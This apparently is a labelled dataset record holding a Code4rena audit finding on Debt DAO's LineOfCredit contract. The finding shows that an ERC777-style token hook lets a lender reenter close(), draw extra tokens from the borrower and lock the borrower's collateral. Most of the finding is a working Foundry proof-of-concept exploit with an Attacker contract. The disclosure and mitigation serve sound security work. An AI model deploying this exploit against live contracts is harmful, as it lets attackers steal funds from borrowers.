@@ -1,0 +1,109 @@
+{
+  "assignment": {
+    "category": "reentrancy",
+    "modes": [
+      "content"
+    ],
+    "rule_ids": [
+      "reentrancy.cross_contract_reentrancy"
+    ],
+    "subcategory": "cross_contract_reentrancy"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "## Lines of code\n\nhttps://github.com/debtdao/Line-of-Credit/blob/e8aa08b44f6132a5ed901f8daa231700c5afeb3a/contracts/modules/credit/LineOfCredit.sol#L388\nhttps://github.com/debtdao/Line-of-Credit/blob/e8aa08b44f6132a5ed901f8daa231700c5afeb3a/contracts/modules/credit/LineOfCredit.sol#L488\n\n\n## Vulnerability details\n\n## Impact\nWhen the credit token is ERC20 extensive with hook, such as ERC777 token, the lender can exploit it to draw out extra tokens from borrower's account. And the 'count' state variable would also be underflowed, cause the line contract can't be 'REPAID', the borrower will never be able to get back the collateral.\n\nP.S.\nSimilar attack on imBTC https://zengo.com/imbtc-defi-hack-explained/\n\n## Proof of Concept\nThe vulnerable point is in '_close()' function,\n```\nfunction _close(Credit memory credit, bytes32 id) internal virtual returns (bool) {\n    // ...\n    if (credit.deposit + credit.interestRepaid > 0) {\n        LineLib.sendOutTokenOrETH( // @audit reentrancy attack from here\n            credit.token,\n            credit.lender,\n            credit.deposit + credit.interestRepaid\n        );\n    }\n    // ...\n}\n```\n\nThe  following testcase shows how to exploit it, put it into a new LenderExploit.t.sol file under 'test' directory, it will pass\n```\npragma solidity 0.8.9;\n\nimport \"forge-std/Test.sol\";\nimport { Denominations } from \"chainlink/Denominations.sol\";\nimport { Address } from \"openzeppelin/utils/Address.sol\";\n\nimport { Spigot } from \"../modules/spigot/Spigot.sol\";\nimport { Escrow } from \"../modules/escrow/Escrow.sol\";\nimport { SecuredLine } from \"../modules/credit/SecuredLine.sol\";\nimport { ILineOfCredit } from \"../interfaces/ILineOfCredit.sol\";\nimport { ISecuredLine } from \"../interfaces/ISecuredLine.sol\";\n\nimport { LineLib } from \"../utils/LineLib.sol\";\nimport { MutualConsent } from \"../utils/MutualConsent.sol\";\n\nimport { MockLine } from \"../mock/MockLine.sol\";\nimport { SimpleOracle } from \"../mock/SimpleOracle.sol\";\nimport { RevenueToken } from \"../mock/RevenueToken.sol\";\n\n\ninterface IHook {\n    function tokensReceived(\n        address from,\n        address to,\n        uint256 amount\n    ) external;\n}\n\ncontract RevenueTokenWithHook is RevenueToken {\n    using Address for address;\n    mapping(address => bool) public registry;\n\n    function _afterTokenTransfer(\n        address from,\n        address to,\n        uint256 amount\n    ) internal virtual override {\n        super._afterTokenTransfer(from, to, amount);\n        if (registry[to]) {\n            IHook(to).tokensReceived(from, to, amount);\n        }\n    }\n\n    function registerHook(address addr) external {\n        registry[addr] = true;\n    }\n}\n\ncontract Attacker is IHook {\n    uint256 constant ATTACK_COUNT = 10;\n    SecuredLine line;\n    address borrower;\n    RevenueTokenWithHook token;\n    uint256 count;\n    bool attackEnable;\n    constructor(address line_, address borrower_, address token_) {\n        line = SecuredLine(payable(line_));\n        borrower = borrower_;\n        token = RevenueTokenWithHook(token_);\n        token.registerHook(address(this));\n    }\n    function tokensReceived(\n            address,\n            address,\n            uint256\n        ) external {\n        if (msg.sender != address(token)) return;\n        if (!attackEnable) return;\n        uint256 count_ = count;\n        if (count_ >= ATTACK_COUNT) return;\n        count = count_ + 1;\n        bytes32 id = line.ids(0);\n        (uint256 deposit,,,,,,) = line.credits(id);\n        token.transfer(address(line), deposit);\n        line.close(id);\n    }\n\n    function enableAttack() external {\n        attackEnable = true;\n    }\n}\n\n\ncontract ExploitCloseFunctionTest is Test {\n    uint256 constant ONE_YEAR = 365.25 days;\n    uint256 constant ATTACK_COUNT = 10;\n    Escrow escrow;\n    Spigot spigot;\n    RevenueTokenWithHook supportedToken1;\n    RevenueToken supportedToken2;\n    RevenueToken unsupportedToken;\n    SimpleOracle oracle;\n    SecuredLine line;\n    uint mintAmount = 100 ether;\n    uint MAX_INT = 115792089237316195423570985008687907853269984665640564039457584007913129639935;\n    uint32 minCollateralRatio = 10000; // 100%\n    uint128 dRate = 100;\n    uint128 fRate = 1;\n    uint ttl = ONE_YEAR;\n\n    address borrower;\n    address arbiter;\n    address lender;\n\n    function setUp() public {\n        borrower = address(20);\n        arbiter = address(this);\n        supportedToken1 = new RevenueTokenWithHook();\n        supportedToken2 = new RevenueToken();\n        unsupportedToken = new RevenueToken();\n\n        spigot = new Spigot(arbiter, borrower, borrower);\n        oracle = new SimpleOracle(address(supportedToken1), address(supportedToken2));\n\n        escrow = new Escrow(minCollateralRatio, address(oracle), arbiter, borrower);\n\n        line = new SecuredLine(\n          address(oracle),\n          arbiter,\n          borrower,\n          payable(address(0)),\n          address(spigot),\n          address(escrow),\n          ONE_YEAR,\n          0\n        );\n        lender = address(new Attacker(address(line), borrower, address(supportedToken1)));\n        assertEq(supportedToken1.registry(lender), true);\n        \n        escrow.updateLine(address(line));\n        spigot.updateOwner(address(line));\n        \n        assertEq(uint(line.init()), uint(LineLib.STATUS.ACTIVE));\n\n        _mintAndApprove();\n        escrow.enableCollateral( address(supportedToken1));\n        escrow.enableCollateral( address(supportedToken2));\n   \n        vm.startPrank(borrower);\n        escrow.addCollateral(1 ether, address(supportedToken2));\n        vm.stopPrank();\n    }\n\n    function testExpoit() public {\n        _addCredit(address(supportedToken1), 1 ether);\n        bytes32 id = line.ids(0);\n        vm.warp(line.deadline() - ttl / 2);\n        line.accrueInterest();\n        (uint256 deposit, , uint256 interestAccrued, , , , ) = line.credits(id);\n        uint256 lenderBalanceBefore = supportedToken1.balanceOf(lender);\n        uint256 lenderBalanceAfterExpected = lenderBalanceBefore + deposit + interestAccrued;\n\n        Attacker(lender).enableAttack();\n        hoax(lender);\n        line.close(id);\n        vm.stopPrank();\n        uint256 lenderBalanceAfter = supportedToken1.balanceOf(lender);\n        assertEq(lenderBalanceAfter, lenderBalanceAfterExpected + interestAccrued * ATTACK_COUNT);\n        (uint256 count,) = line.counts();\n        assertEq(count, MAX_INT - ATTACK_COUNT + 1);\n    }\n\n\n    function _mintAndApprove() internal {\n        deal(lender, mintAmount);\n\n        supportedToken1.mint(borrower, mintAmount);\n        supportedToken1.mint(lender, mintAmount);\n        supportedToken2.mint(borrower, mintAmount);\n        supportedToken2.mint(lender, mintAmount);\n        unsupportedToken.mint(borrower, mintAmount);\n        unsupportedToken.mint(lender, mintAmount);\n\n        vm.startPrank(borrower);\n        supportedToken1.approve(address(escrow), MAX_INT);\n        supportedToken1.approve(address(line), MAX_INT);\n        supportedToken2.approve(address(escrow), MAX_INT);\n        supportedToken2.approve(address(line), MAX_INT);\n        unsupportedToken.approve(address(escrow), MAX_INT);\n        unsupportedToken.approve(address(line), MAX_INT);\n        vm.stopPrank();\n\n        vm.startPrank(lender);\n        supportedToken1.approve(address(escrow), MAX_INT);\n        supportedToken1.approve(address(line), MAX_INT);\n        supportedToken2.approve(address(escrow), MAX_INT);\n        supportedToken2.approve(address(line), MAX_INT);\n        unsupportedToken.approve(address(escrow), MAX_INT);\n        unsupportedToken.approve(address(line), MAX_INT);\n        vm.stopPrank();\n\n    }\n\n    function _addCredit(address token, uint256 amount) public {\n        hoax(borrower);\n        line.addCredit(dRate, fRate, amount, token, lender);\n        vm.stopPrank();\n        hoax(lender);\n        line.addCredit(dRate, fRate, amount, token, lender);\n        vm.stopPrank();\n    }\n\n    receive() external payable {}\n}\n\n```\n\nRelated links:\nhttps://github.com/debtdao/Line-of-Credit/blob/e8aa08b44f6132a5ed901f8daa231700c5afeb3a/contracts/modules/credit/LineOfCredit.sol#L388\nhttps://github.com/debtdao/Line-of-Credit/blob/e8aa08b44f6132a5ed901f8daa231700c5afeb3a/contracts/modules/credit/LineOfCredit.sol#L488\nhttps://github.com/debtdao/Line-of-Credit/blob/e8aa08b44f6132a5ed901f8daa231700c5afeb3a/contracts/utils/EscrowLib.sol#L173\n\n## Tools Used\nVS Code\n\n## Recommended Mitigation Steps\nAdd reentrancy protection on 'close()' function.",
+    "contest_id": "174",
+    "contest_link": "https://code4rena.com/contests/2022-11-debt-dao-contest",
+    "contest_prize_txt": "$115,500 USDC",
+    "finders_count": 4,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 5,
+    "github_link": "https://github.com/code-423n4/2022-11-debtdao-findings/issues/176",
+    "id": "6246",
+    "impact": "MEDIUM",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "adriro"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Ch_301"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "KingNFT"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "__141345__"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Reentrancy"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "119",
+    "protocol_name": "Debt DAO",
+    "protocols_protocol": {
+      "name": "Debt DAO",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Dexes"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Liquidity manager"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Payments"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "RWA Lending"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "m-06-the-lender-can-draw-out-extra-credit-token-from-borrowers-account-code4rena-debt-dao-debt-dao-contest-git",
+    "source_link": "https://code4rena.com/reports/2022-11-debtdao",
+    "sponsor_link": "https://twitter.com/debtdao",
+    "sponsor_name": "Debt DAO",
+    "summary": "\nThis bug report is about a vulnerability found in the LineOfCredit.sol contract, which is part of the Line-of-Credit project. The vulnerability allows the lender to exploit it to draw out extra tokens from borrower's account when the credit token is ERC20 extensive with hook, such as ERC777 token. As a result, the 'count' state variable would also be underflowed, causing the line contract to be unable to be 'REPAID', and the borrower would never be able to get back the collateral. This is similar to an attack on imBTC.\n\nA proof of concept code was provided in the report, which shows how to exploit the vulnerability. The vulnerable point is in the '_close()' function, where there is no reentrancy protection.\n\nThe recommended mitigation step is to add reentrancy protection on the 'close()' function. The tools used to find the vulnerability is VS Code.",
+    "title": "[M-06] The lender can draw out extra credit token from borrower\u2019s account"
+  }
+}
